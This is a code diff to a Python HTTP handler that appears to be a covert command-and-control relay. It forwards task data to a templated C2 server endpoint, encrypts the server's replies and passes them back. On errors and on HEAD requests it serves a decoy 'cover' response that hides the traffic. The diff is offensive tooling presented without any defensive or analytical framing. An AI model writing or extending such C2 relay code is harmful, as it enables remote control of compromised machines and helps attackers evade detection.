@@ -105,10 +105,19 @@ class RequestHandler(BaseHTTPRequestHandler):
         except Exception:
             self._cover()
             return
-        requests.post("{{C2_SERVER}}/api/tasks/" + task_id + "/task_io", data=task)
-        self.send_response(200)
-        self.send_header("Content-Length", "0")
-        self.end_headers()
+        resp = requests.post("{{C2_SERVER}}/api/tasks/" + task_id + "/task_io", data=task)
+        reply = resp.text if resp.status_code == 200 else ''
+        if reply:
+            reply = Crypto.enc(reply)
+            self.send_response(200)
+            self.send_header("Content-Type", "text/plain")
+            self.send_header("Content-Length", str(len(reply)))
+            self.end_headers()
+            self.wfile.write(reply)
+        else:
+            self.send_response(200)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
 
     def do_HEAD(self):    self._cover()
 
